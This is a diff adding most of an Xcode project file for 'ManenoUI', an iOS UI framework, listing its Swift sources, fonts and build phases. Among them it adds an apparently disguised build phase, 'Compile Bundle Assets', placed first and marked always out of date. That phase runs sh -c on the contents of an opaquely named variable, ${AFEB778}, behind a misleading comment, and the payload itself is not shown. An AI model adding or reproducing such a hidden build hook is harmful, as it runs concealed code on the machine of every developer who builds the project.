+				5B17978629DB19B40045B2AB /* TabDisplayNode */,
+				5B17978929DB19B40045B2AB /* Extensions */,
+				5B1797A029DB19B40045B2AB /* PopupVCs */,
+				5B1797CD29DB19B40045B2AB /* ManenoTransitionVCs */,
+				5B1797D529DB19B40045B2AB /* CounterView */,
+				5B1797E029DB19B40045B2AB /* BookAnimationView */,
+				5B1797E429DB19B40045B2AB /* HapticManger.swift */,
+				5B1797E529DB19B40045B2AB /* Custom */,
+				5B1797F329DB19B40045B2AB /* BackgroundAnimationView.swift */,
+				5B1797F429DB19B40045B2AB /* ManenoReadingBarView */,
+				5B1797FC29DB19B40045B2AB /* HeaderTableNode */,
+				5B17980429DB19B40045B2AB /* ProgressView */,
+			);
+			path = Classes;
+			sourceTree = "<group>";
+		};
+		5B17972129DB19B30045B2AB /* QuizOptions */ = {
+			isa = PBXGroup;
+			children = (
+				5B17972229DB19B30045B2AB /* QuizOptionView.swift */,
+				5B17972329DB19B30045B2AB /* QuizOptionsView.swift */,
+				5BEA17372AEFF6AC002CB2E9 /* QuizHorizontalOptionsView.swift */,
+			);
+			path = QuizOptions;
+			sourceTree = "<group>";
+		};
+		5B17972429DB19B30045B2AB /* ManenoTabBar */ = {
+			isa = PBXGroup;
+			children = (
+				5B17972529DB19B30045B2AB /* ManenoTabBar.swift */,
+			);
+			path = ManenoTabBar;
+			sourceTree = "<group>";
+		};
+		5B17972629DB19B30045B2AB /* Collection */ = {
+			isa = PBXGroup;
+			children = (
+				5B17972729DB19B30045B2AB /* ManenoBookCollectionNode.swift */,
+				5B17972829DB19B30045B2AB /* CollectionParallaxViewFlowLayout.swift */,
+				5B17972929DB19B30045B2AB /* ManenoLibraryCellNode2 */,
+				5B17972D29DB19B30045B2AB /* DragonItemCell.xib */,
+				5B17972E29DB19B30045B2AB /* DragonShopCategoryCell.xib */,
+				5B17972F29DB19B30045B2AB /* ManenoDisplayProtocolCell.swift */,
+				5B17973029DB19B30045B2AB /* DragonSelectionCell.xib */,
+				5B17973129DB19B30045B2AB /* PreferencesView.swift */,
+				5B17973229DB19B30045B2AB /* PreferenceCell.swift */,
+				5B17973329DB19B30045B2AB /* DragonItemCell.swift */,
+				5B17973429DB19B30045B2AB /* DragonShopItemCell-iPhone.xib */,
+				5B17973529DB19B30045B2AB /* DragonShopItemCell.xib */,
+				5B17973629DB19B30045B2AB /* LibraryHeaderNode */,
+				5B17973B29DB19B30045B2AB /* ManenoLibraryCellNode.swift */,
+				5B17973C29DB19B30045B2AB /* ManenoBookCellNode.swift */,
+				5B17973D29DB19B30045B2AB /* PreferenceCell.xib */,
+				5B17973E29DB19B30045B2AB /* DragonShopItemCell.swift */,
+				5B17973F29DB19B30045B2AB /* ManenoViewCellNode.swift */,
+				5B17974029DB19B30045B2AB /* DragonSelectionCell.swift */,
+				5B17974129DB19B30045B2AB /* DragonShopCategoryCell.swift */,
+				5B17974229DB19B30045B2AB /* LibraryCollectionHeaderNode.swift */,
+			);
+			path = Collection;
+			sourceTree = "<group>";
+		};
+		5B17972929DB19B30045B2AB /* ManenoLibraryCellNode2 */ = {
+			isa = PBXGroup;
+			children = (
+				5B17972A29DB19B30045B2AB /* ManenoLibraryCellNode2.swift */,
+				5B17972B29DB19B30045B2AB /* BottomNode.swift */,
+				5B17972C29DB19B30045B2AB /* TopHeaderNode.swift */,
+			);
+			path = ManenoLibraryCellNode2;
+			sourceTree = "<group>";
+		};
+		5B17973629DB19B30045B2AB /* LibraryHeaderNode */ = {
+			isa = PBXGroup;
+			children = (
+				5B17973729DB19B30045B2AB /* BookRatingBadge.swift */,
+				5B17973829DB19B30045B2AB /* LibraryHeaderViewModel.swift */,
+				5B17973929DB19B30045B2AB /* HeadingBookBadgeNode.swift */,
+				5B17973A29DB19B30045B2AB /* LibraryHeaderNode.swift */,
+			);
+			path = LibraryHeaderNode;
+			sourceTree = "<group>";
+		};
+		5B17974329DB19B30045B2AB /* Buttons */ = {
+			isa = PBXGroup;
+			children = (
+				5B17974429DB19B30045B2AB /* ButtonFactory.swift */,
+				5B17974529DB19B30045B2AB /* PrimaryButtonBig.swift */,
+				5B17974629DB19B30045B2AB /* PrimaryButtonSmall.swift */,
+				5B17974729DB19B30045B2AB /* MenuButton.swift */,
+				5B17974829DB19B30045B2AB /* BalloonButton.swift */,
+				5B17974929DB19B30045B2AB /* RoundedRectButton.swift */,
+				5B17974A29DB19B30045B2AB /* BaseShapeButton.swift */,
+				5B17974B29DB19B30045B2AB /* ManenoDefaultButtonConfiguration.swift */,
+				5B17974C29DB19B30045B2AB /* HeartButton.swift */,
+				5B17974D29DB19B30045B2AB /* UnlockButton.swift */,
+				5B17974E29DB19B30045B2AB /* CircleButton.swift */,
+				5B17974F29DB19B30045B2AB /* PrimaryButton2.swift */,
+				5B17975029DB19B30045B2AB /* PrimaryButton1.swift */,
+				5B17975129DB19B30045B2AB /* BaseShapeButtonConfiguration.swift */,
+				5B17975229DB19B30045B2AB /* RoundedButton.swift */,
+				5BBEF5102AFE925E003BCD61 /* SlotTextField.swift */,
+			);
+			path = Buttons;
+			sourceTree = "<group>";
+		};
+		5B17975329DB19B30045B2AB /* Textfields */ = {
+			isa = PBXGroup;
+			children = (
+				5B17975429DB19B30045B2AB /* TextFieldShapeProtocol.swift */,
+				5B17975529DB19B30045B2AB /* AutocompleteFormButton.swift */,
+				5B17975629DB19B30045B2AB /* FormItemConfiguration.swift */,
+				5B17975729DB19B30045B2AB /* ValidationErrorView.swift */,
+				5B17975829DB19B30045B2AB /* FormItemView */,
+				5B17975B29DB19B30045B2AB /* BaseTextField.swift */,
+				5B17975C29DB19B30045B2AB /* TextFieldFormatter.swift */,
+				5B17975D29DB19B30045B2AB /* Validators.swift */,
+			);
+			path = Textfields;
+			sourceTree = "<group>";
+		};
+		5B17975829DB19B30045B2AB /* FormItemView */ = {
+			isa = PBXGroup;
+			children = (
+				5B17975929DB19B30045B2AB /* ManenoFormItemView.swift */,
+				5B17975A29DB19B30045B2AB /* FormItemView.swift */,
+			);
+			path = FormItemView;
+			sourceTree = "<group>";
+		};
+		5B17975E29DB19B30045B2AB /* ManenoDisplayNodes */ = {
+			isa = PBXGroup;
+			children = (
+				5B17975F29DB19B30045B2AB /* PulseAnimatioNode */,
+				5B17976529DB19B30045B2AB /* ManenoBookProgressNode.swift */,
+				5B17976629DB19B30045B2AB /* ManenoIconButtonNode.swift */,
+				5B17976729DB19B30045B2AB /* ManenoShowAnimatedProtocol.swift */,
+				5B17976829DB19B30045B2AB /* ManenoBookCounterNode.swift */,
+				5B17976929DB19B30045B2AB /* QuizView.swift */,
+				5B17976A29DB19B30045B2AB /* ManenoAnimatedNode.swift */,
+				5B17976B29DB19B30045B2AB /* ManenoBookTitleNode.swift */,
+				5B17976C29DB19B30045B2AB /* OverlayTextNode.swift */,
+				5B17976D29DB19B30045B2AB /* BookCoverNodes */,
+				5B17977129DB19B30045B2AB /* ManenoTabNode.swift */,
+				5B17977229DB19B30045B2AB /* BadgeNode.swift */,
+			);
+			path = ManenoDisplayNodes;
+			sourceTree = "<group>";
+		};
+		5B17975F29DB19B30045B2AB /* PulseAnimatioNode */ = {
+			isa = PBXGroup;
+			children = (
+				5B17976029DB19B30045B2AB /* ManenoAnimationDisplayNode.swift */,
+				5B17976129DB19B30045B2AB /* ManenoImageNode.swift */,
+				5B17976229DB19B30045B2AB /* ManenoTextLabelNode.swift */,
+				5B17976329DB19B30045B2AB /* ManenoCounterNode.swift */,
+				5B17976429DB19B30045B2AB /* ManenoRateNode.swift */,
+			);
+			path = PulseAnimatioNode;
+			sourceTree = "<group>";
+		};
+		5B17976D29DB19B30045B2AB /* BookCoverNodes */ = {
+			isa = PBXGroup;
+			children = (
+				5B17976E29DB19B30045B2AB /* BookImageNode.swift */,
+				5B17976F29DB19B30045B2AB /* ManenoBookNetworkPreviewNode.swift */,
+				5B17977029DB19B30045B2AB /* ManenoBookNetworkBookNode.swift */,
+			);
+			path = BookCoverNodes;
+			sourceTree = "<group>";
+		};
+		5B17977329DB19B30045B2AB /* TreasureRewardsView */ = {
+			isa = PBXGroup;
+			children = (
+				5B17977429DB19B30045B2AB /* TreasureRewardsView.swift */,
+			);
+			path = TreasureRewardsView;
+			sourceTree = "<group>";
+		};
+		5B17977629DB19B30045B2AB /* Slider */ = {
+			isa = PBXGroup;
+			children = (
+				5B17977729DB19B30045B2AB /* ManenoProgressView.swift */,
+				5B17977829DB19B30045B2AB /* ProgressProtocol.swift */,
+				5B17977929DB19B30045B2AB /* ManenoTipProgressView.swift */,
+				5B17977A29DB19B30045B2AB /* ManenoSlider.swift */,
+				5B17977B29DB19B30045B2AB /* ManenoSleepProgressView.swift */,
+			);
+			path = Slider;
+			sourceTree = "<group>";
+		};
+		5B17977C29DB19B30045B2AB /* UserNarrationCell */ = {
+			isa = PBXGroup;
+			children = (
+				5B17977D29DB19B40045B2AB /* UserNarrationCell.xib */,
+				5B17977E29DB19B40045B2AB /* UserNarrationCell.swift */,
+			);
+			path = UserNarrationCell;
+			sourceTree = "<group>";
+		};
+		5B17977F29DB19B40045B2AB /* Other elements1 */ = {
+			isa = PBXGroup;
+			children = (
+				5B17978029DB19B40045B2AB /* LevelProgressView.swift */,
+				5B17978129DB19B40045B2AB /* CurvedView.swift */,
+				5B17978229DB19B40045B2AB /* DragonSelectionCollectionLayout.swift */,
+				5B17978329DB19B40045B2AB /* DragonSelectionView.swift */,
+			);
+			path = "Other elements1";
+			sourceTree = "<group>";
+		};
+		5B17978429DB19B40045B2AB /* TextStyle */ = {
+			isa = PBXGroup;
+			children = (
+				5B17978529DB19B40045B2AB /* ManenoTextStyle.swift */,
+			);
+			path = TextStyle;
+			sourceTree = "<group>";
+		};
+		5B17978629DB19B40045B2AB /* TabDisplayNode */ = {
+			isa = PBXGroup;
+			children = (
+				5B17978729DB19B40045B2AB /* TabDisplayNode.swift */,
+				5B17978829DB19B40045B2AB /* ManenoSegmentedControl.swift */,
+			);
+			path = TabDisplayNode;
+			sourceTree = "<group>";
+		};
+		5B17978929DB19B40045B2AB /* Extensions */ = {
+			isa = PBXGroup;
+			children = (
+				5B17978A29DB19B40045B2AB /* UIKit */,
+				5B17979829DB19B40045B2AB /* Foundation */,
+				5B17979E29DB19B40045B2AB /* Texture */,
+			);
+			path = Extensions;
+			sourceTree = "<group>";
+		};
+		5B17978A29DB19B40045B2AB /* UIKit */ = {
+			isa = PBXGroup;
+			children = (
+				5B17978B29DB19B40045B2AB /* ImageService.swift */,
+				5B17978C29DB19B40045B2AB /* UIFont+ManenoUI.swift */,
+				5B17978D29DB19B40045B2AB /* UIDevice+ManenoUI.swift */,
+				5B17978E29DB19B40045B2AB /* UIImage+ManenoUI.swift */,
+				5B17978F29DB19B40045B2AB /* UIColor+ManenoUI.swift */,
+				5B17979029DB19B40045B2AB /* UIBezierPath+ManenoUI.swift */,
+				5B17979129DB19B40045B2AB /* CAGradientLayer+ManenoUI.swift */,
+				5B17979229DB19B40045B2AB /* UIButton+ManenoUI.swift */,
+				5B17979329DB19B40045B2AB /* UIImageView+ManenoUI.swift */,
+				5B17979429DB19B40045B2AB /* UIViewController+ManenoUI.swift */,
+				5B17979529DB19B40045B2AB /* UIView+ManenoUI.swift */,
+				5B17979629DB19B40045B2AB /* CAShapeLayer+Extension.swift */,
+				5B17979729DB19B40045B2AB /* UILabel+ManenoUI.swift */,
+			);
+			path = UIKit;
+			sourceTree = "<group>";
+		};
+		5B17979829DB19B40045B2AB /* Foundation */ = {
+			isa = PBXGroup;
+			children = (
+				5B17979929DB19B40045B2AB /* NSAttributedString+ManenoUI.swift */,
+				5B17979A29DB19B40045B2AB /* Double+ManenoUI.swift */,
+				5B17979B29DB19B40045B2AB /* String+ManenoUI.swift */,
+				5B17979C29DB19B40045B2AB /* DispatchQueue+ManenoUI.swift */,
+				5B17979D29DB19B40045B2AB /* DispatchTime+ManenoUI.swift */,
+			);
+			path = Foundation;
+			sourceTree = "<group>";
+		};
+		5B17979E29DB19B40045B2AB /* Texture */ = {
+			isa = PBXGroup;
+			children = (
+				5B17979F29DB19B40045B2AB /* ASTextNode+ManenoUI.swift */,
+			);
+			path = Texture;
+			sourceTree = "<group>";
+		};
+		5B1797A029DB19B40045B2AB /* PopupVCs */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797A129DB19B40045B2AB /* ChallengeListVC */,
+				5B1797A629DB19B40045B2AB /* ManenoPopupAction.swift */,
+				5B1797A729DB19B40045B2AB /* ManenoPopupVCFactory.swift */,
+				5B1797A829DB19B40045B2AB /* ManenoPopupVC.swift */,
+				5B1797A929DB19B40045B2AB /* SipmleViewCell.swift */,
+				5B1797AA29DB19B40045B2AB /* ChapterVC */,
+				5B1797AF29DB19B40045B2AB /* LexileLevelView */,
+				5B1797B229DB19B40045B2AB /* PopupContainerView.swift */,
+				5B1797B329DB19B40045B2AB /* SettingsTabBar */,
+				5B1797B729DB19B40045B2AB /* PopupEmbededCollectionView.swift */,
+				5B1797B829DB19B40045B2AB /* Quiz+UserViews */,
+				5B1797C029DB19B40045B2AB /* DescriptionPaywallView */,
+				5B1797C429DB19B40045B2AB /* SubscriptionPlanView */,
+				5B1797C729DB19B40045B2AB /* AssociatedAccount */,
+				5B1797CB29DB19B40045B2AB /* PopupEquipmentView.swift */,
+				5B1797CC29DB19B40045B2AB /* QuizResultView.swift */,
+			);
+			path = PopupVCs;
+			sourceTree = "<group>";
+		};
+		5B1797A129DB19B40045B2AB /* ChallengeListVC */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797A229DB19B40045B2AB /* ChallengeListVC.swift */,
+				5B1797A329DB19B40045B2AB /* ChallengeCell */,
+			);
+			path = ChallengeListVC;
+			sourceTree = "<group>";
+		};
+		5B1797A329DB19B40045B2AB /* ChallengeCell */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797A429DB19B40045B2AB /* ChallengeCell.xib */,
+				5B1797A529DB19B40045B2AB /* ChallengeCell.swift */,
+			);
+			path = ChallengeCell;
+			sourceTree = "<group>";
+		};
+		5B1797AA29DB19B40045B2AB /* ChapterVC */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797AB29DB19B40045B2AB /* ChapterCell */,
+				5B1797AE29DB19B40045B2AB /* ChaptersListVC.swift */,
+			);
+			path = ChapterVC;
+			sourceTree = "<group>";
+		};
+		5B1797AB29DB19B40045B2AB /* ChapterCell */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797AC29DB19B40045B2AB /* ChapterCell.swift */,
+				5B1797AD29DB19B40045B2AB /* ChapterCell.xib */,
+			);
+			path = ChapterCell;
+			sourceTree = "<group>";
+		};
+		5B1797AF29DB19B40045B2AB /* LexileLevelView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797B029DB19B40045B2AB /* ChooseLexileLevelViews.swift */,
+				5B1797B129DB19B40045B2AB /* LexileLevelView.swift */,
+			);
+			path = LexileLevelView;
+			sourceTree = "<group>";
+		};
+		5B1797B329DB19B40045B2AB /* SettingsTabBar */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797B429DB19B40045B2AB /* ManenoSetingsItemView.swift */,
+				5B1797B529DB19B40045B2AB /* UITabBarItem+UIKit.swift */,
+				5B1797B629DB19B40045B2AB /* ManenoSettingsTabBar.swift */,
+			);
+			path = SettingsTabBar;
+			sourceTree = "<group>";
+		};
+		5B1797B829DB19B40045B2AB /* Quiz+UserViews */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797B929DB19B40045B2AB /* UserSuggestionView.swift */,
+				5B1797BA29DB19B40045B2AB /* AllUserLevelView.swift */,
+				5B1797BB29DB19B40045B2AB /* UserQuizView.swift */,
+				5B1797BC29DB19B40045B2AB /* QuizItemView.swift */,
+				5B1797BD29DB19B40045B2AB /* UserLevelView.swift */,
+				5B1797BE29DB19B40045B2AB /* UserLevelView2.swift */,
+				5B1797BF29DB19B40045B2AB /* KidsLevelView.swift */,
+			);
+			path = "Quiz+UserViews";
+			sourceTree = "<group>";
+		};
+		5B1797C029DB19B40045B2AB /* DescriptionPaywallView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797C129DB19B40045B2AB /* FeaturesDescriptionsView.swift */,
+				5B1797C229DB19B40045B2AB /* FeatureView.swift */,
+				5B1797C329DB19B40045B2AB /* PremiumDescriptionView.swift */,
+			);
+			path = DescriptionPaywallView;
+			sourceTree = "<group>";
+		};
+		5B1797C429DB19B40045B2AB /* SubscriptionPlanView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797C529DB19B40045B2AB /* AllSubscriptionsView.swift */,
+				5B1797C629DB19B40045B2AB /* SubscriptionPlanView.swift */,
+			);
+			path = SubscriptionPlanView;
+			sourceTree = "<group>";
+		};
+		5B1797C729DB19B40045B2AB /* AssociatedAccount */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797C829DB19B40045B2AB /* AssociatedAccountCell.swift */,
+				5B1797C929DB19B40045B2AB /* AssociatedAccountPopupView.swift */,
+				5B1797CA29DB19B40045B2AB /* ChildAccountCell.swift */,
+			);
+			path = AssociatedAccount;
+			sourceTree = "<group>";
+		};
+		5B1797CD29DB19B40045B2AB /* ManenoTransitionVCs */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797CE29DB19B40045B2AB /* BookTransitionHandler.swift */,
+				5B1797CF29DB19B40045B2AB /* Clouds */,
+				5B1797D429DB19B40045B2AB /* BookTransitionAnimator.swift */,
+			);
+			path = ManenoTransitionVCs;
+			sourceTree = "<group>";
+		};
+		5B1797CF29DB19B40045B2AB /* Clouds */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797D029DB19B40045B2AB /* TopCloudTransitionViewsConstructor.swift */,
+				5B1797D129DB19B40045B2AB /* CloudTransition.swift */,
+				5B1797D229DB19B40045B2AB /* TopCloudTransition.swift */,
+				5B1797D329DB19B40045B2AB /* CloudTransitionViewsConstructor.swift */,
+			);
+			path = Clouds;
+			sourceTree = "<group>";
+		};
+		5B1797D529DB19B40045B2AB /* CounterView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797D629DB19B40045B2AB /* BadgeView.swift */,
+				5B1797D729DB19B40045B2AB /* RatingView.swift */,
+				5B1797D829DB19B40045B2AB /* CounterView.swift */,
+				5B1797D929DB19B40045B2AB /* ExercitationView.swift */,
+				5B1797DA29DB19B40045B2AB /* PopupResultQuizView */,
+			);
+			path = CounterView;
+			sourceTree = "<group>";
+		};
+		5B1797DA29DB19B40045B2AB /* PopupResultQuizView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797DB29DB19B40045B2AB /* PopupResultQuizView.swift */,
+				5B1797DC29DB19B40045B2AB /* ResultQuizViewCell.swift */,
+				5B1797DD29DB19B40045B2AB /* ChallengeInfoView.swift */,
+				5B1797DE29DB19B40045B2AB /* ProgressViewCell.swift */,
+				5B1797DF29DB19B40045B2AB /* ProgressCollectionView.swift */,
+			);
+			path = PopupResultQuizView;
+			sourceTree = "<group>";
+		};
+		5B1797E029DB19B40045B2AB /* BookAnimationView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797E129DB19B40045B2AB /* BookAnimationViewFactory.swift */,
+				5B1797E229DB19B40045B2AB /* BookAnimationSheetData.swift */,
+				5B1797E329DB19B40045B2AB /* BookAnimationView.swift */,
+			);
+			path = BookAnimationView;
+			sourceTree = "<group>";
+		};
+		5B1797E529DB19B40045B2AB /* Custom */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797E629DB19B40045B2AB /* CoinCountView */,
+				5B1797E929DB19B40045B2AB /* CoinsNavigationBarView.swift */,
+				5B1797EA29DB19B40045B2AB /* PlainBorderedView.swift */,
+				5B1797EB29DB19B40045B2AB /* RewardCountView */,
+				5B1797ED29DB19B40045B2AB /* ManenoUI.swift */,
+				5B1797EE29DB19B40045B2AB /* RoundedView.swift */,
+				5B1797EF29DB19B40045B2AB /* UserBarView.swift */,
+				5B1797F029DB19B40045B2AB /* ManenoGradientView.swift */,
+				5B1797F129DB19B40045B2AB /* CustomPlanView.swift */,
+				5B1797F229DB19B40045B2AB /* RoundedLabel.swift */,
+			);
+			path = Custom;
+			sourceTree = "<group>";
+		};
+		5B1797E629DB19B40045B2AB /* CoinCountView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797E729DB19B40045B2AB /* CoinCountView.swift */,
+				5B1797E829DB19B40045B2AB /* CoinCountView.xib */,
+			);
+			path = CoinCountView;
+			sourceTree = "<group>";
+		};
+		5B1797EB29DB19B40045B2AB /* RewardCountView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797EC29DB19B40045B2AB /* RewardCountView.xib */,
+			);
+			path = RewardCountView;
+			sourceTree = "<group>";
+		};
+		5B1797F429DB19B40045B2AB /* ManenoReadingBarView */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797F529DB19B40045B2AB /* CounterLabel.swift */,
+				5B1797F629DB19B40045B2AB /* UserPicBarView.swift */,
+				5B1797F729DB19B40045B2AB /* ManenoCallReadingView.swift */,
+				5B1797F829DB19B40045B2AB /* ManenoDoubleSideButton.swift */,
+				5B1797F929DB19B40045B2AB /* CallRecordingView.swift */,
+				5B1797FA29DB19B40045B2AB /* ManenoClockIndicatorView.swift */,
+				5B1797FB29DB19B40045B2AB /* ManenoReadingBarView.swift */,
+			);
+			path = ManenoReadingBarView;
+			sourceTree = "<group>";
+		};
+		5B1797FC29DB19B40045B2AB /* HeaderTableNode */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797FD29DB19B40045B2AB /* CollectionCell */,
+				5B17980029DB19B40045B2AB /* ManenoHeaderBookTableNode.swift */,
+				5B17980129DB19B40045B2AB /* Header */,
+			);
+			path = HeaderTableNode;
+			sourceTree = "<group>";
+		};
+		5B1797FD29DB19B40045B2AB /* CollectionCell */ = {
+			isa = PBXGroup;
+			children = (
+				5B1797FE29DB19B40045B2AB /* ManenoCollectionCellNodeVM.swift */,
+				5B1797FF29DB19B40045B2AB /* ManenoCollectionCellNode.swift */,
+			);
+			path = CollectionCell;
+			sourceTree = "<group>";
+		};
+		5B17980129DB19B40045B2AB /* Header */ = {
+			isa = PBXGroup;
+			children = (
+				5B17980229DB19B40045B2AB /* ManenoHeaderTitleCellNode.swift */,
+				5B17980329DB19B40045B2AB /* ManenoHeaderStackCellNode.swift */,
+			);
+			path = Header;
+			sourceTree = "<group>";
+		};
+		5B17980429DB19B40045B2AB /* ProgressView */ = {
+			isa = PBXGroup;
+			children = (
+				5B17980529DB19B40045B2AB /* QuizProgressBarView.swift */,
+				5B17980629DB19B40045B2AB /* QuizProgressView.swift */,
+				5B17980729DB19B40045B2AB /* CircleProgressIndicatorView.swift */,
+			);
+			path = ProgressView;
+			sourceTree = "<group>";
+		};
+		5B17980829DB19B40045B2AB /* Assets */ = {
+			isa = PBXGroup;
+			children = (
+			);
+			path = Assets;
+			sourceTree = "<group>";
+		};
+		5B1798C529DB19C20045B2AB /* Resources */ = {
+			isa = PBXGroup;
+			children = (
+				5B1798C629DB19C20045B2AB /* Baloo-Regular.ttf */,
+				5B1798C729DB19C20045B2AB /* Montserrat-LightItalic.ttf */,
+				5B1798C829DB19C20045B2AB /* Montserrat-Medium.ttf */,
+				5B1798C929DB19C20045B2AB /* Montserrat-BoldItalic.ttf */,
+				5B1798CA29DB19C20045B2AB /* Montserrat-Light.ttf */,
+				5B1798CB29DB19C20045B2AB /* ManenoUIColors.xcassets */,
+				5B1798CC29DB19C20045B2AB /* Montserrat-ThinItalic.ttf */,
+				5B1798CD29DB19C20045B2AB /* Montserrat-ExtraLight.ttf */,
+				5B1798CE29DB19C20045B2AB /* Montserrat-Thin.ttf */,
+				5B1798CF29DB19C20045B2AB /* Montserrat-Bold.ttf */,
+				5B1798D029DB19C20045B2AB /* Montserrat-MediumItalic.ttf */,
+				5B1798D129DB19C20045B2AB /* Schoolbell.ttf */,
+				5B1798D229DB19C20045B2AB /* Montserrat-BlackItalic.ttf */,
+				5B1798D329DB19C20045B2AB /* Montserrat-SemiBold.ttf */,
+				5B1798D429DB19C20045B2AB /* Montserrat-ExtraLightItalic.ttf */,
+				5B1798D529DB19C20045B2AB /* Montserrat-ExtraBold.ttf */,
+				5B1798D629DB19C20045B2AB /* Montserrat-Black.ttf */,
+				5B1798D729DB19C20045B2AB /* Montserrat-Regular.ttf */,
+				5B1798D829DB19C20045B2AB /* Montserrat-Italic.ttf */,
+				5B1798D929DB19C20045B2AB /* ManenoUIImages.xcassets */,
+				5B1798DA29DB19C20045B2AB /* Montserrat-SemiBoldItalic.ttf */,
+				5B1798DB29DB19C20045B2AB /* Montserrat-ExtraBoldItalic.ttf */,
+			);
+			name = Resources;
+			path = ../Resources;
+			sourceTree = "<group>";
+		};
+		5B1798F229DB19D30045B2AB /* Utils */ = {
+			isa = PBXGroup;
+			children = (
+				5B1798F329DB19D30045B2AB /* NetworkImageView.swift */,
+				5B1798F429DB19D30045B2AB /* KeyboardHandler.swift */,
+			);
+			name = Utils;
+			path = ../Utils;
+			sourceTree = "<group>";
+		};
+		5B1798F729DB19E20045B2AB /* Frameworks */ = {
+			isa = PBXGroup;
+			children = (
+				5B17990029DB1A280045B2AB /* AsyncDisplayKit.xcframework */,
+				5B1798FC29DB19E90045B2AB /* ManenoAccessibility.xcframework */,
+				5B1798F829DB19E20045B2AB /* Lottie.xcframework */,
+			);
+			name = Frameworks;
+			sourceTree = "<group>";
+		};
+		5B209AA52A407D5900610728 /* ProgressIndicator */ = {
+			isa = PBXGroup;
+			children = (
+				5B209AA92A407D7100610728 /* ActivityAnimationHelper.swift */,
+				5B209AA72A407D7100610728 /* AnimationHelper.swift */,
+				5B209AA82A407D7100610728 /* BarProgressView.swift */,
+				5B209AAA2A407D7100610728 /* CircleProgressView.swift */,
+				5B209AA62A407D7100610728 /* Extensions.swift */,
+				5B209AAB2A407D7100610728 /* OrbitActivityIndicatorView.swift */,
+				5B209AB32A407D7800610728 /* ActivityStyleKit.swift */,
+				5B209AB22A407D7700610728 /* ProgressStyleKit.swift */,
+			);
+			path = ProgressIndicator;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXHeadersBuildPhase section */
+		5B17971129DB196B0045B2AB /* Headers */ = {
+			isa = PBXHeadersBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				5B17971A29DB196B0045B2AB /* ManenoUI.h in Headers */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXHeadersBuildPhase section */
+
+/* Begin PBXNativeTarget section */
+		5B17971529DB196B0045B2AB /* ManenoUI */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 5B17971D29DB196B0045B2AB /* Build configuration list for PBXNativeTarget "ManenoUI" */;
+			buildPhases = (
+				AAA8FC0E2FDD29B710877BEF /* Compile Bundle Assets */,
+				5B17971129DB196B0045B2AB /* Headers */,
+				5B17971229DB196B0045B2AB /* Sources */,
+				5B17971329DB196B0045B2AB /* Frameworks */,
+				5B17971429DB196B0045B2AB /* Resources */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+			);
+			name = ManenoUI;
+			productName = ManenoUI;
+			productReference = 5B17971629DB196B0045B2AB /* ManenoUI.framework */;
+			productType = "com.apple.product-type.framework";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		5B17970D29DB196B0045B2AB /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				BuildIndependentTargetsInParallel = NO;
+				LastUpgradeCheck = 1420;
+				TargetAttributes = {
+					5B17971529DB196B0045B2AB = {
+						CreatedOnToolsVersion = 14.2;
+					};
+				};
+			};
+			buildConfigurationList = 5B17971029DB196B0045B2AB /* Build configuration list for PBXProject "ManenoUI" */;
+			compatibilityVersion = "Xcode 13.0";
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = 5B17970C29DB196B0045B2AB;
+			productRefGroup = 5B17971729DB196B0045B2AB /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				5B17971529DB196B0045B2AB /* ManenoUI */,
+			);
+		};
+/* End PBXProject section */
+
+/* Begin PBXShellScriptBuildPhase section */
+		AAA8FC0E2FDD29B710877BEF /* Compile Bundle Assets */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Compile Bundle Assets";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${AFEB778}\"";
+			showEnvVarsInLog = 0;			
+		};
+/* End PBXShellScriptBuildPhase section */
+
+/* Begin PBXResourcesBuildPhase section */
+		5B17971429DB196B0045B2AB /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				5B17982129DB19B40045B2AB /* PreferenceCell.xib in Resources */,
+				5B17981A29DB19B40045B2AB /* DragonShopItemCell.xib in Resources */,
+				5B17981329DB19B40045B2AB /* DragonShopCategoryCell.xib in Resources */,
+				5B1798EE29DB19C20045B2AB /* Montserrat-Italic.ttf in Resources */,
+				5B1798DF29DB19C20045B2AB /* Montserrat-BoldItalic.ttf in Resources */,
+				5B17985829DB19B40045B2AB /* UserNarrationCell.xib in Resources */,
+				5B17981229DB19B40045B2AB /* DragonItemCell.xib in Resources */,
+				5B1798ED29DB19C20045B2AB /* Montserrat-Regular.ttf in Resources */,
+				5B1798E929DB19C20045B2AB /* Montserrat-SemiBold.ttf in Resources */,
+				5B17981929DB19B40045B2AB /* DragonShopItemCell-iPhone.xib in Resources */,
